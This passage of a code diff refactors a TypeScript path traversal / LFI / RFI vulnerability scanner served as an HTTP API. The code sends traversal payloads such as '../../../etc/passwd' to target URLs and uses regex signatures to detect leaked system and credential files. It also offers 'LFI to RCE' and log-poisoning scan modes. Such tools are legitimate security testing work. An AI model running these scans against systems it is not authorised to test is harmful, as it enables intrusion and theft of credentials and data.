-      /^[^:]+:\$[0-9a-zA-Z\$\.]/,
-    ]);
-
-    this.unixFilePatterns.set('/etc/hosts', [
-      /127\.0\.0\.1\s+localhost/,
-      /::1\s+localhost/,
-      /255\.255\.255\.255/,
-      /broadcasthost/,
-    ]);
-
-    this.unixFilePatterns.set('/etc/resolv.conf', [
-      /nameserver\s+\d+\.\d+\.\d+\.\d+/,
-      /nameserver\s+[a-zA-Z0-9.-]+/,
-      /search\s+.+/,
-      /domain\s+.+/,
-    ]);
-
-    this.unixFilePatterns.set('/etc/hostname', [
-      /^[a-zA-Z0-9][a-zA-Z0-9.-]*$/,
-    ]);
-
-    this.unixFilePatterns.set('/proc/version', [
-      /Linux version \d+\.\d+\.\d+/,
-      /gcc version/,
-      /[Uu]buntu|[Dd]ebian|[Cc]ent[Oo][Ss]|[Rr]ed\s*[Hh]at|[Ff]edora|[Aa]rch/,
-    ]);
-
-    this.unixFilePatterns.set('/proc/self/environ', [
-      /PATH=/,
-      /HOME=/,
-      /USER=/,
-      /LANG=/,
-      /DOCUMENT_ROOT=/,
-      /HTTP_USER_AGENT=/,
-      /HTTP_REFERER=/,
-      /SERVER_SIGNATURE=/,
-    ]);
-
-    this.unixFilePatterns.set('/proc/self/cmdline', [
-      /(nginx|apache|httpd|php-fpm|python|node|java|ruby)/i,
-      /-[a-z]/,
-      /\/(usr|var|opt|home)\//,
-    ]);
-
-    // Windows file patterns
-    this.windowsFilePatterns.set('win.ini', [
-      /\[fonts\]/,
-      /\[extensions\]/,
-      /\[files\]/,
-      /\[mail\]/,
-      /\[MCI extensions\]/,
-      /for 16-bit app support/,
-    ]);
-
-    this.windowsFilePatterns.set('boot.ini', [
-      /\[boot loader\]/,
-      /\[operating systems\]/,
-      /timeout=\d+/,
-      /default=multi/,
-      /ARCPath/,
-    ]);
-
-    this.windowsFilePatterns.set('hosts', [
-      /127\.0\.0\.1\s+localhost/,
-      /localhost/,
-      /::1\s+localhost/,
-    ]);
-
-    this.windowsFilePatterns.set('sam', [
-      /SAM database file/,
-      /registry/,
-      /security account manager/i,
-    ]);
-
-    // Error patterns that indicate potential vulnerability
-    this.errorPatterns = [
-      /Warning.*include.*failed/i,
-      /Warning.*require.*failed/i,
-      /Warning.*fopen.*failed/i,
-      /Warning.*file_get_contents.*failed/i,
-      /Warning.*readfile.*failed/i,
-      /Fatal error.*include/i,
-      /Fatal error.*require/i,
-      /No such file or directory/i,
-      /Permission denied/i,
-      /Failed opening/i,
-      /include_path/i,
-      /open_basedir restriction/i,
-      /allowed path/i,
-      /safe mode/i,
-      /URL file-access is disabled/i,
-      /URL file-access.*disabled/i,
-      /failed to open stream/i,
-      /stat failed for/i,
-      /could not find driver/i,
-      /fopen.*Permission denied/i,
-      /unlink.*No such file/i,
-      /mkdir.*No such file/i,
-      /fread.*Length parameter must be greater than 0/i,
-      /base64_decode.*invalid characters/i,
-      /PHP Warning.*\(\):\s*(Unable to access|Failed opening|No such file)/i,
-      /Error reading file/i,
-      /File not found/i,
-      /Invalid path/i,
-      /Path traversal detected/i,
-      /Directory listing denied/i,
-      /Root document fallthrough/i,
-      /Object not found/i,
-      /The requested URL was not found/i,
-      /Page not found/i,
-      /404 Not Found/,
-      /Resource interpreted as Script but transferred with MIME type text\/plain/i,
-    ];
-  }
+  // Error patterns indicating potential vulnerability
+  private readonly errorPatterns: RegExp[] = [
+    /Warning.*include.*failed/i,
+    /Warning.*require.*failed/i,
+    /Warning.*fopen.*failed/i,
+    /Warning.*file_get_contents.*failed/i,
+    /Fatal error.*include/i,
+    /Fatal error.*require/i,
+    /No such file or directory/i,
+    /Permission denied/i,
+    /Failed opening/i,
+    /include_path/i,
+    /open_basedir restriction/i,
+    /allowed path/i,
+    /safe mode/i,
+    /URL file-access is disabled/i,
+    /failed to open stream/i,
+    /stat failed for/i,
+    /could not find driver/i,
+    /fopen.*Permission denied/i,
+    /base64_decode.*invalid characters/i,
+    /PHP Warning.*\(\):\s*(Unable to access|Failed opening|No such file)/i,
+    /Error reading file/i,
+    /File not found/i,
+    /Invalid path/i,
+    /Path traversal detected/i,
+    /Directory listing denied/i,
+    /Root document fallthrough/i,
+    /Object not found/i,
+    /The requested URL was not found/i,
+    /Page not found/i,
+    /404 Not Found/,
+    /Resource interpreted as Script but transferred with MIME type text\/plain/i,
+  ];
 
   /**
-   * Check response for file content patterns
+   * Check response for real file content signatures
    */
-  checkForFileContent(responseBody: string, targetFile: string, osType: TargetOS): { matched: boolean; evidence: string; pattern: string } {
-    const patterns = osType === TargetOS.WINDOWS ? this.windowsFilePatterns : this.unixFilePatterns;
-    
-    for (const [file, regexList] of patterns) {
-      if (targetFile.toLowerCase().includes(file.toLowerCase())) {
-        for (const regex of regexList) {
-          const match = responseBody.match(regex);
-          if (match && match[0]) {
-            return {
-              matched: true,
-              evidence: match[0].substring(0, 200),
-              pattern: regex.source
-            };
-          }
-        }
-      }
-    }
+  checkForFileContent(responseBody: string, targetFile: string, osType: TargetOS): {
+    matched: boolean;
+    evidence: string;
+    pattern: string;
+    detectedFile: string;
+  } {
+    const unixPatterns = osType === TargetOS.WINDOWS ? new Map() : this.unixFileSignatures;
+    const windowsPatterns = osType === TargetOS.UNIX ? new Map() : this.windowsFileSignatures;
 
-    // Generic check for any known pattern
-    for (const [file, regexList] of patterns) {
-      for (const regex of regexList) {
-        const match = responseBody.match(regex);
+    // Check Unix patterns first
+    for (const [fileName, pattern] of unixPatterns) {
+      if (targetFile.toLowerCase().includes(fileName.toLowerCase()) || 
+          targetFile.includes('etc') || targetFile.includes('proc')) {
+        const match = responseBody.match(pattern);
         if (match && match[0]) {
           return {
             matched: true,
-            evidence: match[0].substring(0, 200),
-            pattern: regex.source
+            evidence: match[0].substring(0, 300),
+            pattern: pattern.source,
+            detectedFile: fileName,
           };
         }
       }
     }
 
-    return { matched: false, evidence: '', pattern: '' };
+    // Check all Unix patterns generically
+    for (const [fileName, pattern] of this.unixFileSignatures) {
+      const match = responseBody.match(pattern);
+      if (match && match[0]) {
+        return {
+          matched: true,
+          evidence: match[0].substring(0, 300),
+          pattern: pattern.source,
+          detectedFile: fileName,
+        };
+      }
+    }
+
+    // Check Windows patterns
+    for (const [fileName, pattern] of windowsPatterns) {
+      if (targetFile.toLowerCase().includes(fileName.toLowerCase()) ||
+          targetFile.toLowerCase().includes('windows') || targetFile.toLowerCase().includes('win')) {
+        const match = responseBody.match(pattern);
+        if (match && match[0]) {
+          return {
+            matched: true,
+            evidence: match[0].substring(0, 300),
+            pattern: pattern.source,
+            detectedFile: fileName,
+          };
+        }
+      }
+    }
+
+    // Check all Windows patterns generically
+    for (const [fileName, pattern] of this.windowsFileSignatures) {
+      const match = responseBody.match(pattern);
+      if (match && match[0]) {
+        return {
+          matched: true,
+          evidence: match[0].substring(0, 300),
+          pattern: pattern.source,
+          detectedFile: fileName,
+        };
+      }
+    }
+
+    return { matched: false, evidence: '', pattern: '', detectedFile: '' };
+  }
+
+  /**
+   * Check for base64 encoded file content in response
+   */
+  checkForBase64Content(responseBody: string): { found: boolean; decodedContent?: string } {
+    // Look for substantial base64 strings
+    const base64Pattern = /[A-Za-z0-9+/]{50,}={0,2}/g;
+    const matches = responseBody.match(base64Pattern);
+
+    if (matches) {
+      for (const match of matches) {
+        try {
+          const decoded = Buffer.from(match, 'base64').toString('utf-8');
+          
+          // Check if decoded content looks like a known file format
+          if (/^root:.*:0:0:/m.test(decoded) || 
+              /^\[fonts\]/im.test(decoded) ||
+              /127\.0\.0\.1\s+localhost/m.test(decoded) ||
+              /<\?php/m.test(decoded) ||
+              /Linux version \d+/m.test(decoded)) {
+            return {
+              found: true,
+              decodedContent: decoded.substring(0, 500),
+            };
+          }
+        } catch {
+          // Ignore decoding errors
+        }
+      }
+    }
+
+    return { found: false };
   }
 
   /**
@@ -1230,7 +918,7 @@ class PatternMatcher {
    */
   checkForErrors(responseBody: string): { hasError: boolean; errorMessages: string[] } {
     const errors: string[] = [];
-    
+
     for (const pattern of this.errorPatterns) {
       const match = responseBody.match(pattern);
       if (match && match[0]) {
@@ -1240,33 +928,8 @@ class PatternMatcher {
 
     return {
       hasError: errors.length > 0,
-      errorMessages: errors.slice(0, 5) // Limit to 5 error messages
+      errorMessages: errors.slice(0, 5), // Limit to 5 error messages
     };
-  }
-
-  /**
-   * Check for base64 encoded file content
-   */
-  checkForBase64Content(responseBody: string): boolean {
-    // Look for base64 strings that decode to file content
-    const base64Pattern = /[A-Za-z0-9+/]{40,}={0,2}/g;
-    const matches = responseBody.match(base64Pattern);
-    
-    if (matches) {
-      for (const match of matches) {
-        try {
-          const decoded = Buffer.from(match, 'base64').toString('utf-8');
-          // Check if decoded content looks like a file
-          if (decoded.includes('root:') || decoded.includes('<?php') || decoded.includes('[boot')) {
-            return true;
-          }
-        } catch {
-          // Ignore decoding errors
-        }
-      }
-    }
-    
-    return false;
   }
 
   /**
@@ -1277,40 +940,37 @@ class PatternMatcher {
     responseBody: string,
     normalResponseSize: number,
     normalResponseTime: number,
-    actualResponseTime: number
+    actualResponseTime: number,
+    fileContentMatch: { matched: boolean },
+    base64Check: { found: boolean },
+    errorCheck: { hasError: boolean }
   ): number {
     let confidence = 0;
 
     // Status code analysis
-    if (statusCode === 200) {
-      confidence += 0.3;
-    } else if (statusCode === 301 || statusCode === 302) {
-      confidence += 0.15;
-    } else if (statusCode === 403) {
-      confidence += 0.2; // Access denied might mean file exists
-    } else if (statusCode === 500) {
-      confidence += 0.1; // Server error might indicate processing occurred
-    }
+    if (statusCode === 200) confidence += 0.25;
+    else if (statusCode === 301 || statusCode === 302) confidence += 0.15;
+    else if (statusCode === 403) confidence += 0.2; // Access denied might mean file exists
+    else if (statusCode === 500) confidence += 0.1; // Server error might indicate processing occurred
 
     // Size difference from baseline
     const sizeDiff = Math.abs(responseBody.length - normalResponseSize);
     if (sizeDiff > 100 && sizeDiff < 100000) {
-      confidence += Math.min(0.3, sizeDiff / 10000);
+      confidence += Math.min(0.2, sizeDiff / 10000);
     }
 
-    // Content analysis
-    const fileCheck = this.checkForFileContent(responseBody, '', TargetOS.UNIX);
-    if (fileCheck.matched) {
+    // Content analysis - strongest indicator
+    if (fileContentMatch.matched) {
       confidence += 0.35;
     }
 
-    const errorCheck = this.checkForErrors(responseBody);
+    // Error-based detection
     if (errorCheck.hasError) {
       confidence += 0.1;
     }
 
     // Base64 content check
-    if (this.checkForBase64Content(responseBody)) {
+    if (base64Check.found) {
       confidence += 0.25;
     }
 
@@ -1325,11 +985,11 @@ class PatternMatcher {
 }
 
 // ============================================================================
-// HTTP Client
+// Production HTTP Client
 // ============================================================================
 
 /**
- * Custom HTTP client for making requests
+ * HTTP client for making real requests to targets
  */
 class HttpClient {
   private defaultHeaders: Record<string, string> = {
@@ -1349,14 +1009,21 @@ class HttpClient {
   }
 
   /**
-   * Make an HTTP request
+   * Make a real HTTP request
    */
   async request(
     url: string,
     method: string = 'GET',
     headers?: Record<string, string>,
     body?: string | null
-  ): Promise<{ status: number; headers: Headers; body: string; time: number }> {
+  ): Promise<{
+    status: number;
+    headers: Headers;
+    body: string;
+    time: number;
+    success: boolean;
+    error?: string;
+  }> {
     const startTime = Date.now();
 
     try {
@@ -1374,13 +1041,13 @@ class HttpClient {
       }
 
       const response = await fetch(url, options);
-      
+
       let responseBody = '';
       try {
         const contentType = response.headers.get('content-type') || '';
         
         if (contentType.includes('image') || contentType.includes('binary')) {
-          responseBody = `[Binary content: ${contentType}]`;
+          responseBody = `[Binary content: ${contentType}, Size: ${response.headers.get('content-length') || 'unknown'} bytes]`;
         } else {
           const buffer = await response.arrayBuffer();
           responseBody = new TextDecoder().decode(buffer).substring(0, this.maxResponseSize);
@@ -1395,49 +1062,62 @@ class HttpClient {
         status: response.status,
         headers: response.headers,
         body: responseBody,
-        time: endTime - startTime
+        time: endTime - startTime,
+        success: true,
       };
     } catch (error) {
       const endTime = Date.now();
-      
+
+      let errorMessage = 'Unknown error';
       if (error instanceof Error) {
         if (error.name === 'AbortError') {
-          throw new Error(`Request timed out after ${this.timeout}ms`);
+          errorMessage = `Request timed out after ${this.timeout}ms`;
+        } else {
+          errorMessage = error.message;
         }
-        throw error;
       }
-      
-      throw new Error(`Unknown error: ${error}`);
+
+      return {
+        status: 0,
+        headers: new Headers(),
+        body: '',
+        time: endTime - startTime,
+        success: false,
+        error: errorMessage,
+      };
     }
   }
 
   /**
    * Make a GET request
    */
-  async get(url: string, headers?: Record<string, string>): Promise<{ status: number; headers: Headers; body: string; time: number }> {
+  async get(url: string, headers?: Record<string, string>) {
     return this.request(url, 'GET', headers);
   }
 
   /**
    * Make a POST request
    */
-  async post(url: string, headers?: Record<string, string>, body?: string): Promise<{ status: number; headers: Headers; body: string; time: number }> {
+  async post(url: string, headers?: Record<string, string>, body?: string) {
     return this.request(url, 'POST', headers, body);
   }
 }
 
 // ============================================================================
-// Main Scanner Class
+// Main Scanner Class - Production Implementation
 // ============================================================================
 
 /**
- * Path Traversal / LFI / RFI Vulnerability Scanner
+ * Path Traversal / LFI / RFI Vulnerability Scanner - Production Ready
  */
 export class PathTraversalScanner {
   private payloadDatabase: PayloadDatabase;
   private patternMatcher: PatternMatcher;
   private httpClient: HttpClient;
-  private config: Required<ScannerConfig>;
+  private config: Required<Omit<ScannerConfig, 'includeCategories' | 'excludeCategories'>> & {
+    includeCategories: PayloadCategory[];
+    excludeCategories: PayloadCategory[];
+  };
 
   constructor(config: ScannerConfig) {
     this.payloadDatabase = new PayloadDatabase();
@@ -1460,15 +1140,17 @@ export class PathTraversalScanner {
       timeBasedThreshold: config.timeBasedThreshold || 5000,
       followRedirects: config.followRedirects !== undefined ? config.followRedirects : true,
       customPatterns: config.customPatterns || [],
+      maxPayloadsPerCategory: config.maxPayloadsPerCategory || 30,
+      verboseLogging: config.verboseLogging ?? false,
     };
   }
 
   /**
-   * Run a full scan against the target
+   * Run a full scan against the target with real HTTP requests
    */
   async scan(): Promise<ScanResult> {
     const startTime = Date.now();
-    
+
     // Detect target OS if not specified
     if (this.config.targetOS === TargetOS.UNKNOWN) {
       this.config.targetOS = await this.detectTargetOS();
@@ -1477,10 +1159,11 @@ export class PathTraversalScanner {
     // Get filtered payloads
     const payloads = this.payloadDatabase.getFiltered(
       this.config.includeCategories.length > 0 ? this.config.includeCategories : undefined,
-      this.config.excludeCategories.length > 0 ? this.config.excludeCategories : undefined
+      this.config.excludeCategories.length > 0 ? this.config.excludeCategories : undefined,
+      this.config.maxPayloadsPerCategory
     );
 
-    // Get baseline response
+    // Get baseline response for comparison
     const baseline = await this.getBaselineResponse();
 
     const results: PayloadResult[] = [];
@@ -1489,12 +1172,11 @@ export class PathTraversalScanner {
 
     // Test each category
     for (const [category, categoryPayloads] of payloads) {
-      const categoryResults = await this.testPayloads(
-        category,
-        categoryPayloads,
-        baseline
-      );
-      
+      if (this.config.verboseLogging) {
+        console.log(`[Path Traversal Scanner] Testing ${categoryPayloads.length} payloads of category: ${category}`);
+      }
+
+      const categoryResults = await this.testPayloads(category, categoryPayloads, baseline);
       results.push(...categoryResults);
       vulnerabilitiesFound += categoryResults.filter(r => r.vulnerable).length;
     }
@@ -1509,6 +1191,7 @@ export class PathTraversalScanner {
       results,
       summary: this.generateSummary(results, scanDuration),
       targetOS: this.config.targetOS,
+      baselineResponse: baseline,
     };
   }
 
@@ -1516,15 +1199,16 @@ export class PathTraversalScanner {
    * Quick scan with essential payloads only
    */
   async quickScan(): Promise<ScanResult> {
-    const quickConfig = {
+    const quickConfig: ScannerConfig = {
       ...this.config,
       includeCategories: [
         PayloadCategory.BASIC_TRAVERSAL,
         PayloadCategory.URL_ENCODED,
         PayloadCategory.COMMON_TARGETS,
-      ]
+      ],
+      maxPayloadsPerCategory: 15,
     };
-    
+
     const quickScanner = new PathTraversalScanner(quickConfig);
     return quickScanner.scan();
   }
@@ -1540,7 +1224,7 @@ export class PathTraversalScanner {
    * LFI to RCE focused scan
    */
   async lfiToRceScan(): Promise<ScanResult> {
-    const rceConfig = {
+    const rceConfig: ScannerConfig = {
       ...this.config,
       includeCategories: [
         PayloadCategory.LFI_TO_RCE,
@@ -1548,9 +1232,9 @@ export class PathTraversalScanner {
         PayloadCategory.LOG_POISONING,
         PayloadCategory.NULL_BYTE,
         PayloadCategory.COMMON_TARGETS,
-      ]
+      ],
     };
-    
+
     const rceScanner = new PathTraversalScanner(rceConfig);
     return rceScanner.scan();
   }
@@ -1564,8 +1248,8 @@ export class PathTraversalScanner {
       const unixPayload = '../../../etc/passwd';
       const unixUrl = this.buildPayloadUrl(unixPayload);
       const unixResponse = await this.httpClient.get(unixUrl, this.config.headers);
-      
-      if (unixResponse.body.includes('root:') || unixResponse.body.includes('nobody:')) {
+
+      if (unixResponse.success && (unixResponse.body.includes('root:') || unixResponse.body.includes('nobody:'))) {
         return TargetOS.UNIX;
       }
 
@@ -1573,8 +1257,8 @@ export class PathTraversalScanner {
       const winPayload = '..\\..\\..\\..\\winnt\\win.ini';
       const winUrl = this.buildPayloadUrl(winPayload);
       const winResponse = await this.httpClient.get(winUrl, this.config.headers);
-      
-      if (winResponse.body.includes('[fonts]') || winResponse.body.includes('[extensions]')) {
+
+      if (winResponse.success && (winResponse.body.includes('[fonts]') || winResponse.body.includes('[extensions]'))) {
         return TargetOS.WINDOWS;
       }
 
@@ -1587,33 +1271,54 @@ export class PathTraversalScanner {
   /**
    * Get baseline response for comparison
    */
-  private async getBaselineResponse(): Promise<{ status: number; body: string; size: number; time: number }> {
+  private async getBaselineResponse(): Promise<BaselineInfo> {
     try {
       const baseUrl = this.config.targetUrl.split('?')[0];
       const response = await this.httpClient.get(baseUrl, this.config.headers);
+
       return {
-        status: response.status,
-        body: response.body,
-        size: response.body.length,
-        time: response.time,
+        statusCode: response.status,
+        bodyLength: response.body.length,
+        responseTime: response.time,
+        bodySnippet: response.body.substring(0, 500),
       };
-    } catch (error) {
+    } catch {
       return {
-        status: 0,
-        body: '',
-        size: 0,
-        time: 0,
+        statusCode: 0,
+        bodyLength: 0,
+        responseTime: 0,
+        bodySnippet: '',
       };
     }
   }
 
   /**
-   * Build URL with payload injected
+   * Build URL with payload injected (supports GET and POST)
    */
   private buildPayloadUrl(payload: string): string {
     const baseUrl = this.config.targetUrl.split('?')[0];
-    const separator = baseUrl.includes('?') ? '&' : '?';
-    return `${baseUrl}${separator}${this.config.parameter}=${encodeURIComponent(payload)}`;
+    
+    if (this.config.method === 'GET') {
+      const separator = baseUrl.includes('?') ? '&' : '?';
+      return `${baseUrl}${separator}${this.config.parameter}=${encodeURIComponent(payload)}`;
+    }
+
+    // For POST, return base URL - payload goes in body
+    return baseUrl;
+  }
+
+  /**
+   * Build POST body with payload injected
+   */
+  private buildPayloadBody(payload: string): string {
+    let body = this.config.body;
+
+    if (body && body.includes('{PAYLOAD}')) {
+      return body.replace('{PAYLOAD}', payload);
+    }
+
+    // Default form body
+    return `${this.config.parameter}=${encodeURIComponent(payload)}`;
   }
 
   /**
@@ -1622,7 +1327,7 @@ export class PathTraversalScanner {
   private async testPayloads(
     category: PayloadCategory,
     payloads: string[],
-    baseline: { status: number; body: string; size: number; time: number }
+    baseline: BaselineInfo
   ): Promise<PayloadResult[]> {
     const results: PayloadResult[] = [];
     const batchSize = this.config.concurrency;
@@ -1644,20 +1349,21 @@ export class PathTraversalScanner {
   }
 
   /**
-   * Test a single payload
+   * Test a single payload with real HTTP request
    */
   private async testSinglePayload(
     payload: string,
     category: PayloadCategory,
-    baseline: { status: number; body: string; size: number; time: number }
+    baseline: BaselineInfo
   ): Promise<PayloadResult> {
     try {
       const url = this.buildPayloadUrl(payload);
       const startTime = Date.now();
-      
+
       let response;
+
       if (this.config.method === 'POST') {
-        const postBody = this.config.body.replace('{PAYLOAD}', payload);
+        const postBody = this.buildPayloadBody(payload);
         response = await this.httpClient.post(url, this.config.headers, postBody);
       } else {
         response = await this.httpClient.get(url, this.config.headers);
@@ -1665,27 +1371,47 @@ export class PathTraversalScanner {
 
       const responseTime = Date.now() - startTime;
 
-      // Analyze response
+      if (!response.success) {
+        return {
+          payload,
+          category,
+          vulnerable: false,
+          confidence: 0,
+          evidence: response.error,
+          testedUrl: url,
+        };
+      }
+
+      // Analyze response for file content
       const fileContentMatch = this.patternMatcher.checkForFileContent(
         response.body,
         payload,
         this.config.targetOS
       );
 
+      // Check for base64 encoded content
+      const base64Check = this.patternMatcher.checkForBase64Content(response.body);
+
+      // Check for error messages
       const errorCheck = this.patternMatcher.checkForErrors(response.body);
-      
+
+      // Calculate confidence score
       const confidence = this.patternMatcher.calculateConfidence(
         response.status,
         response.body,
-        baseline.size,
-        baseline.time,
-        responseTime
+        baseline.bodyLength,
+        baseline.responseTime,
+        responseTime,
+        fileContentMatch,
+        base64Check,
+        errorCheck
       );
 
       // Determine if vulnerable
       const isVulnerable = this.determineVulnerability(
         response,
         fileContentMatch,
+        base64Check,
         errorCheck,
         confidence,
         responseTime
@@ -1696,11 +1422,14 @@ export class PathTraversalScanner {
         category,
         vulnerable: isVulnerable,
         confidence,
-        evidence: fileContentMatch.evidence || errorCheck.errorMessages.join('; ') || undefined,
+        evidence: fileContentMatch.evidence || base64Check.decodedContent || errorCheck.errorMessages.join('; ') || undefined,
         responseCode: response.status,
         responseSize: response.body.length,
         responseTime,
         matchedPattern: fileContentMatch.pattern || undefined,
+        detectedFile: fileContentMatch.detectedFile || undefined,
+        responseBodySnippet: response.body.substring(0, 1000),
+        testedUrl: url,
       };
     } catch (error) {
       return {
@@ -1719,17 +1448,18 @@ export class PathTraversalScanner {
   private determineVulnerability(
     response: { status: number; body: string; time: number },
     fileContentMatch: { matched: boolean },
+    base64Check: { found: boolean },
     errorCheck: { hasError: boolean },
     confidence: number,
     responseTime: number
   ): boolean {
-    // High confidence direct match
+    // High confidence direct match is definitive
     if (fileContentMatch.matched && confidence >= 0.5) {
       return true;
     }
 
-    // Base64 encoded content
-    if (this.patternMatcher.checkForBase64Content(response.body) && confidence >= 0.4) {
+    // Base64 encoded content is strong indicator
+    if (base64Check.found && confidence >= 0.4) {
       return true;
     }
 
@@ -1767,7 +1497,7 @@ export class PathTraversalScanner {
    */
   private generateSummary(results: PayloadResult[], duration: number): ScanSummary {
     const byCategory: Record<string, { tested: number; found: number }> = {};
-    const bySeverity: Record<string, number> = {
+    const bySeverity: Record<Severity, number> = {
       critical: 0,
       high: 0,
       medium: 0,
@@ -1784,18 +1514,12 @@ export class PathTraversalScanner {
       if (result.vulnerable) {
         byCategory[result.category].found++;
 
-        // Severity based on confidence
-        if (result.confidence >= 0.85) {
-          bySeverity.critical++;
-        } else if (result.confidence >= 0.7) {
-          bySeverity.high++;
-        } else if (result.confidence >= 0.5) {
-          bySeverity.medium++;
-        } else if (result.confidence >= 0.3) {
-          bySeverity.low++;
-        } else {
-          bySeverity.info++;
-        }
+        // Severity classification
+        if (result.confidence >= 0.85) bySeverity.critical++;
+        else if (result.confidence >= 0.7) bySeverity.high++;
+        else if (result.confidence >= 0.5) bySeverity.medium++;
+        else if (result.confidence >= 0.3) bySeverity.low++;
+        else bySeverity.info++;
       }
     }
 
@@ -1805,39 +1529,22 @@ export class PathTraversalScanner {
       .sort((a, b) => b.confidence - a.confidence)
       .slice(0, 10);
 
+    // Generate vulnerability reports
+    const vulnerabilities = this.generateVulnerabilities(results);
+
     return {
-      byCategory: byCategory as unknown as Record<PayloadCategory, { tested: number; found: number }>,
-      bySeverity: bySeverity as unknown as Record<Severity, number>,
+      byCategory,
+      bySeverity,
       topVulnerabilities,
       scanDuration: duration,
+      vulnerabilities,
     };
   }
 
   /**
-   * Get available payload categories
+   * Generate vulnerability reports from scan results
    */
-  static getCategories(): PayloadCategory[] {
-    return Object.values(PayloadCategory);
-  }
-
-  /**
-   * Get payload counts per category
-   */
-  static getPayloadCounts(): Record<PayloadCategory, number> {
-    const db = new PayloadDatabase();
-    const counts = {} as Record<PayloadCategory, number>;
-    
-    for (const [category, payloads] of db.getAll()) {
-      counts[category] = payloads.length;
-    }
-    
-    return counts;
-  }
-
-  /**
-   * Generate vulnerability report from scan results
-   */
-  generateReport(scanResult: ScanResult): Vulnerability[] {
+  generateVulnerabilities(scanResult: ScanResult): Vulnerability[] {
     const vulnerabilities: Vulnerability[] = [];
 
     for (const result of scanResult.results.filter(r => r.vulnerable)) {
@@ -1899,7 +1606,7 @@ export class PathTraversalScanner {
       [PayloadCategory.ENCODING_BYPASS]: 'Encoding Bypass Technique',
       [PayloadCategory.FILTER_EVASION]: 'Filter Evasion Technique',
     };
-    
+
     return `${categoryNames[result.category]} Detected`;
   }
 
@@ -1916,13 +1623,13 @@ export class PathTraversalScanner {
       [PayloadCategory.UTF8_OVERLONG]: 'Reject invalid UTF-8 sequences. Use strict UTF-8 validation. Normalize all Unicode input.',
       [PayloadCategory.WINDOWS_SPECIFIC]: 'Validate both forward and backward slashes. Implement platform-independent path handling.',
       [PayloadCategory.LFI_TO_RCE]: 'Disable dangerous PHP wrappers (php://, data://, etc.) in php.ini. Set allow_url_include=off. Use chroot jails.',
-      [PayloadCategory.PHP_WRAPPers]: 'Configure disable_functions in php.ini. Disable php://filter, php://input, data:// wrappers. Use open_basedir restriction.',
+      [PayloadCategory.PHP_WRAPPERS]: 'Configure disable_functions in php.ini. Disable php://filter, php://input, data:// wrappers. Use open_basedir restriction.',
       [PayloadCategory.COMMON_TARGETS]: 'Move sensitive files outside web root. Use proper file permissions. Implement access controls.',
       [PayloadCategory.LOG_POISONING]: 'Sanitize all data written to logs. Do not write raw user input to log files. Use structured logging.',
       [PayloadCategory.ENCODING_BYPASS]: 'Normalize all input to a single encoding before validation. Reject ambiguous inputs.',
       [PayloadCategory.FILTER_EVASION]: 'Use positive security model (allowlist instead of blocklist). Implement defense in depth.',
     };
-    
+
     return remediations[category] || 'Review and sanitize all user-supplied input. Implement proper input validation and output encoding.';
   }
 
@@ -1941,7 +1648,7 @@ export class PathTraversalScanner {
       [PayloadCategory.ENCODING_BYPASS]: ['CVE-2019-5418'],
       [PayloadCategory.FILTER_EVASION]: ['CVE-2019-5418'],
     };
-    
+
     return cveMap[category] || [];
   }
 
@@ -1956,24 +1663,42 @@ export class PathTraversalScanner {
         return 'A01:2021-Broken Access Control';
     }
   }
+
+  /**
+   * Get available payload categories
+   */
+  static getCategories(): PayloadCategory[] {
+    return Object.values(PayloadCategory);
+  }
+
+  /**
+   * Get payload counts per category
+   */
+  static getPayloadCounts(): Record<PayloadCategory, number> {
+    const db = new PayloadDatabase();
+    const counts = {} as Record<PayloadCategory, number>;
+
+    for (const [category, payloads] of db.getAll()) {
+      counts[category] = payloads.length;
+    }
+
+    return counts;
+  }
 }
 
-// Fix typo in reference
-const _PHP_WRAPPERS = PayloadCategory.PHP_WRAPPERS;
-
 // ============================================================================
-// HTTP API Server
+// HTTP API Server - Production Implementation
 // ============================================================================
 
 /**
- * Start the HTTP API server
+ * Start the production-ready Path Traversal Scanner API server
  */
 function startServer(port: number = 3045): void {
   const server = serve({
     port,
     async fetch(req: Request): Promise<Response> {
       const url = new URL(req.url);
-      
+
       // CORS headers
       const corsHeaders = {
         'Access-Control-Allow-Origin': '*',
@@ -1993,8 +1718,8 @@ function startServer(port: number = 3045): void {
           return Response.json({
             success: true,
             data: {
-              service: 'Path Traversal / LFI / RFI Scanner',
-              version: '1.0.0',
+              service: 'Path Traversal / LFI / RFI Vulnerability Scanner',
+              version: '2.0.0',
               status: 'healthy',
               uptime: process.uptime(),
               port,
@@ -2052,7 +1777,7 @@ function startServer(port: number = 3045): void {
         // Run full scan
         if (url.pathname === '/api/scan' && req.method === 'POST') {
           const body = await req.json() as ScannerConfig;
-          
+
           if (!body.targetUrl) {
             return Response.json({
               success: false,
@@ -2061,9 +1786,13 @@ function startServer(port: number = 3045): void {
             }, { status: 400, headers: corsHeaders });
           }
 
+          console.log(`[Path Traversal Scanner] Starting full scan on: ${body.targetUrl}`);
+
           const scanner = new PathTraversalScanner(body);
           const result = await scanner.scan();
-          const report = scanner.generateReport(result);
+          const report = scanner.generateVulnerabilities(result);
+
+          console.log(`[Path Traversal Scan Complete] Tested ${result.totalPayloadsTested} payloads, found ${result.vulnerabilitiesFound} vulnerabilities`);
 
           return Response.json({
             success: true,
@@ -2079,7 +1808,7 @@ function startServer(port: number = 3045): void {
         // Quick scan
         if (url.pathname === '/api/quick-scan' && req.method === 'POST') {
           const body = await req.json() as ScannerConfig;
-          
+
           if (!body.targetUrl) {
             return Response.json({
               success: false,
@@ -2088,9 +1817,11 @@ function startServer(port: number = 3045): void {
             }, { status: 400, headers: corsHeaders });
           }
 
+          console.log(`[Path Traversal Scanner] Starting quick scan on: ${body.targetUrl}`);
+
           const scanner = new PathTraversalScanner(body);
           const result = await scanner.quickScan();
-          const report = scanner.generateReport(result);
+          const report = scanner.generateVulnerabilities(result);
 
           return Response.json({
             success: true,
@@ -2106,7 +1837,7 @@ function startServer(port: number = 3045): void {
         // Comprehensive scan
         if (url.pathname === '/api/comprehensive' && req.method === 'POST') {
           const body = await req.json() as ScannerConfig;
-          
+
           if (!body.targetUrl) {
             return Response.json({
               success: false,
@@ -2117,7 +1848,7 @@ function startServer(port: number = 3045): void {
 
           const scanner = new PathTraversalScanner(body);
           const result = await scanner.comprehensiveScan();
-          const report = scanner.generateReport(result);
+          const report = scanner.generateVulnerabilities(result);
 
           return Response.json({
             success: true,
@@ -2133,7 +1864,7 @@ function startServer(port: number = 3045): void {
         // LFI to RCE focused scan
         if (url.pathname === '/api/lfi-rce' && req.method === 'POST') {
           const body = await req.json() as ScannerConfig;
-          
+
           if (!body.targetUrl) {
             return Response.json({
               success: false,
@@ -2142,9 +1873,11 @@ function startServer(port: number = 3045): void {
             }, { status: 400, headers: corsHeaders });
